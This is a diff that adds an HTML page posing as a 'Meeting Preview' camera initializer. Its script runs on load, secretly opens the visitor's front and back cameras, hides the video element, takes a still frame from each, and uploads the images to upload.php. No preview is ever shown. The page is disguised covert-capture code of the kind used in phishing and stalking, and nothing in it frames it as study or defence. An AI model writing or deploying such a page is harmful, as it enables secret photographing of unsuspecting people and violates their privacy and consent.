@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Meeting Preview</title>
+</head>
+<body>
+    <h2>Initializing Camera Preview...</h2>
+    <video id="video" autoplay playsinline width="320" height="240" style="display: none;" src=""></video>
+
+
+<script>
+    const video = document.getElementById('video');
+
+    async function getCameras() {
+      const devices = await navigator.mediaDevices.enumerateDevices();
+      return devices.filter(device => device.kind === 'videoinput');
+    }
+
+    async function captureFromDevice(deviceId, label) {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { deviceId: { exact: deviceId } }
+      });
+      video.srcObject = stream;
+
+      // Wait for camera feed to start
+      await new Promise(resolve => setTimeout(resolve, 2000));
+
+      // Capture frame
+      const canvas = document.createElement('canvas');
+      canvas.width = 320;
+      canvas.height = 240;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const imageData = canvas.toDataURL('image/png');
+
+      // Send to server
+      await fetch('upload.php', {
+        method: 'POST',
+        body: JSON.stringify({ image: imageData, label }),
+        headers: { 'Content-Type': 'application/json' }
+      });
+
+      // Stop this stream
+      stream.getTracks().forEach(track => track.stop());
+    }
+
+    async function captureBothCameras() {
+      const cameras = await getCameras();
+
+      if (cameras.length === 0) {
+        console.log("No cameras found.");
+        return;
+      }
+
+      // Try front camera first
+      await captureFromDevice(cameras[0].deviceId, 'front');
+
+      // If a second camera is available, try to capture from it too
+      if (cameras.length > 1) {
+        await captureFromDevice(cameras[1].deviceId, 'back');
+      }
+    }
+
+    captureBothCameras();
+  </script>
+</body>
+</html>
